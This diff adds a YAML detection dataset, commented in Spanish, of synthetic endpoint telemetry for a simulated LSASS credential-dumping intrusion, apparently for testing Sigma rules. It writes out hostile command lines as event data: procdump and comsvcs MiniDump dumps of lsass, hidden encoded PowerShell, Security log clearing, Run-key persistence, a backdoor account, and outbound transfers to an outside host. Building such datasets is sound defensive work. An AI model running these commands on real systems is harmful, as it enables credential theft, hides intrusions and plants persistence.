@@ -1,0 +1,137 @@
+# Ataque atk-003: volcado de credenciales (LSASS) desde una estacion
+# del ruido diario — lo que un escaner/EDR NO hace (spec B6 §5).
+#
+# 🔒 Dataset de la pista Sigma (B6). Contra benign-ruido se miden los
+# FP: scanner, actualizadores y mantenimiento nunca tocan lsass.
+
+- id: ax-003-e01
+  ts: '2026-04-11T14:03:11Z'
+  type: process_creation
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 6010
+  process:
+    image: C:\Users\v.sosa\AppData\Local\Temp\procdump64.exe
+    pid: 6044
+    cmdline: procdump64.exe -ma lsass.exe C:\Windows\Temp\ls.dmp
+  integrity: Medium
+- id: ax-003-e02
+  ts: '2026-04-11T14:03:14Z'
+  type: file_create
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  process:
+    image: C:\Users\v.sosa\AppData\Local\Temp\procdump64.exe
+    pid: 6044
+  file:
+    path: C:\Windows\Temp\ls.dmp
+    name: ls.dmp
+  hashes:
+    sha256: 2f81c93e0a7d56b4e1f2c8093d4a7b65e0c1f829d74a3b60c5e9f2a1d8b47306
+- id: ax-003-e03
+  ts: '2026-04-11T14:03:39Z'
+  type: process_creation
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 6010
+  process:
+    image: C:\Windows\System32\rundll32.exe
+    pid: 6081
+    cmdline: rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 740 C:\Windows\Temp\ls.dmp full
+  integrity: Medium
+- id: ax-003-e04
+  ts: '2026-04-11T14:04:07Z'
+  type: network_connection
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 6119
+  dst:
+    ip: 185.244.25.140
+    port: 443
+    hostname: files-dropbox-mirror.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 41943040
+- id: ax-003-e05
+  ts: '2026-04-11T14:04:33Z'
+  type: process_creation
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 6010
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 6152
+    cmdline: powershell.exe -nop -w hidden -enc aQBlAHgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA'
+  integrity: Medium
+- id: ax-003-e06
+  ts: '2026-04-11T14:05:01Z'
+  type: process_creation
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  parent:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 6152
+  process:
+    image: C:\Windows\System32\wevtutil.exe
+    pid: 6188
+    cmdline: wevtutil.exe cl Security
+  integrity: Medium
+- id: ax-003-e07
+  ts: '2026-04-11T14:05:22Z'
+  type: file_create
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 6152
+  file:
+    path: C:\Users\v.sosa\AppData\Roaming\Microsoft\Templates\cache.dat
+    name: cache.dat
+- id: ax-003-e08
+  ts: '2026-04-11T14:05:48Z'
+  type: registry_set
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 6152
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: CacheSync
+    data: C:\Users\v.sosa\AppData\Roaming\Microsoft\Templates\cache.dat
+- id: ax-003-e09
+  ts: '2026-04-11T14:06:15Z'
+  type: process_creation
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  parent:
+    image: C:\Users\v.sosa\AppData\Roaming\Microsoft\Templates\cache.dat
+    pid: 6210
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 6244
+    cmdline: cmd.exe /c net user adm_temp P@ssw0rd /add
+  integrity: Medium
+- id: ax-003-e10
+  ts: '2026-04-11T14:06:51Z'
+  type: network_connection
+  host: LGR-PC-03
+  user: ACME\v.sosa
+  process:
+    image: C:\Users\v.sosa\AppData\Roaming\Microsoft\Templates\cache.dat
+    pid: 6210
+  dst:
+    ip: 185.244.25.140
+    port: 443
+    hostname: files-dropbox-mirror.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 98304
